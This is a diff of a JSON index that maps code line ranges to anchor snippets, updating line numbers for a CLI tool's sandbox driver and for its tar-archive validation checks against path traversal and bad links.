-  "cli/src/deep-scan/sbx-driver.mjs:436-444": {
+  "cli/src/deep-scan/sbx-driver.mjs:434-442": {
    "file": "cli/src/deep-scan/sbx-driver.mjs",
    "start": "async openSetupEgress(registries) {",
    "end": "},"
   },
-  "cli/src/deep-scan/sbx-driver.mjs:599": {
+  "cli/src/deep-scan/sbx-driver.mjs:596": {
    "file": "cli/src/deep-scan/sbx-driver.mjs",
    "start": "if (plan.installLayer.npm !== undefined) await installPackage(plan.installLayer);"
   },
@@ -4647,46 +4647,46 @@ The setup container is removed with every process in it; environment variables s
    "start": "if (\"size\" in pax || Object.keys(pax).some((k) => k.startsWith(\"GNU.sparse\"))) {",
    "end": "}"
   },
-  "cli/src/stage/implement/carry.mjs:272-274": {
+  "cli/src/stage/implement/carry.mjs:288-290": {
    "file": "cli/src/stage/implement/carry.mjs",
    "start": "if (!name || name.startsWith(\"/\") || parts.some((p) => p === \"\" || p === \".\" || p === \"..\")) {",
    "end": "}"
   },
-  "cli/src/stage/implement/carry.mjs:275-278": {
+  "cli/src/stage/implement/carry.mjs:291-294": {
    "file": "cli/src/stage/implement/carry.mjs",
    "start": "const root = roots.find((r) => within(name, r));",
    "end": "}"
   },
-  "cli/src/stage/implement/carry.mjs:275-279": {
+  "cli/src/stage/implement/carry.mjs:291-295": {
    "file": "cli/src/stage/implement/carry.mjs",
    "start": "const root = roots.find((r) => within(name, r));",
    "end": "if (within(name, \"workspace/.git\")) return fail(\"an entry lies in the workspace's .git/\");"
   },
-  "cli/src/stage/implement/carry.mjs:279": {
+  "cli/src/stage/implement/carry.mjs:295": {
    "file": "cli/src/stage/implement/carry.mjs",
    "start": "if (within(name, \"workspace/.git\")) return fail(\"an entry lies in the workspace's .git/\");"
   },
-  "cli/src/stage/implement/carry.mjs:280-283": {
+  "cli/src/stage/implement/carry.mjs:296-299": {
    "file": "cli/src/stage/implement/carry.mjs",
    "start": "for (let i = 1; i \u003c= parts.length; i++) {",
    "end": "}"
   },
-  "cli/src/stage/implement/carry.mjs:284-285": {
+  "cli/src/stage/implement/carry.mjs:300-301": {
    "file": "cli/src/stage/implement/carry.mjs",
    "start": "if (type === \"1\") {",
    "end": "if (!files.has(target)) return fail(`a hard link names no earlier file: /${name}`);"
   },
-  "cli/src/stage/implement/carry.mjs:286-292": {
+  "cli/src/stage/implement/carry.mjs:302-308": {
    "file": "cli/src/stage/implement/carry.mjs",
    "start": "} else if (type === \"2\") {",
    "end": "}"
   },
-  "cli/src/stage/implement/carry.mjs:293-298": {
+  "cli/src/stage/implement/carry.mjs:309-314": {
    "file": "cli/src/stage/implement/carry.mjs",
    "start": "const mode = octal(h, 100, 8);",
    "end": "}"
   },
-  "cli/src/stage/implement/carry.mjs:302": {
+  "cli/src/stage/implement/carry.mjs:318": {
    "file": "cli/src/stage/implement/carry.mjs",
    "start": "if (!reached.has(\"workspace\")) return fail(\"the archive holds no workspace\");"
   },
